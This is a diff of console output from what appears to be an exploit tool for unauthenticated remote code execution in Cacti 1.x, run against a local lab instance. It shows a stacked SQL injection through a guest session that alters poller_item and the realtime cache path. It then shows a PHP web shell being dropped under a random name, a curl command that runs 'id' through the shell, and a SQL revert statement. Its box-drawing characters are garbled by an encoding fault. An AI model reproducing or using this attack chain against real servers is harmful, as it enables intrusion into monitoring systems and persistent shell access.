@@ -8,9 +8,17 @@
              unauthenticated rce  ┬À  cacti 1.x  ┬À  guest account             
                                 by thiscitze                                 
 
+ÔöîÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÉ
+Ôöé   target   http://127.0.0.1:8099                                          Ôöé
+Ôöé       os   win                                                            Ôöé
+Ôöé  webroot   C:/Users/thero/AppData/Local/Temp/cactilab/cacti-release-1.2.  Ôöé
+Ôöé            31                                                             Ôöé
+Ôöé    shell   4h2s_icarri.php                                                Ôöé
+ÔööÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöİ
+
 Ô£ô preflight: guest session, csrf, preview
-  baseline      77 ms  
-  injected    3085 ms  
+  baseline     118 ms  
+  injected    3151 ms  
 Ô£ô sql injection: stacked statement, 3s window
   realtime_cache_path -> C:/Windows/Temp
   data_local.host_id aligned with poller_item
@@ -18,7 +26,7 @@
                                                                             
   webroot                           preview    realtime     fetch   result  
  ÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇÔöÇ 
-  ÔÇĞcacti-release-1.2.31/demo.php       90ms       677ms       38B   hit     
+  ÔÇĞelease-1.2.31/4h2s_icarri.php      122ms      1026ms       38B   hit     
                                                                             
 Ô£ô upload: write shell, verify over http
 
@@ -27,10 +35,11 @@
 Ôöé  SHELL DROPPED                                                            Ôöé
 Ôöé                                                                           Ôöé
 Ôöé    target    http://127.0.0.1:8099                                        Ôöé
-Ôöé     shell    http://127.0.0.1:8099/demo.php                               Ôöé
+Ôöé     shell    http://127.0.0.1:8099/4h2s_icarri.php                        Ôöé
 Ôöé    verify    desktop-ziu4hva\thero                                        Ôöé
+Ôöé      time    9.1s                                                         Ôöé
 Ôöé                                                                           Ôöé
-Ôöé  curl 'http://127.0.0.1:8099/demo.php?c=id'                               Ôöé
+Ôöé  curl 'http://127.0.0.1:8099/4h2s_icarri.php?c=id'                        Ôöé
 Ôöé                                                                           Ôöé
 Ôöé  revert: UPDATE poller_item SET action=<original>, arg1=<original> WHERE  Ôöé
 Ôöé  local_data_id=<id>;                                                      Ôöé
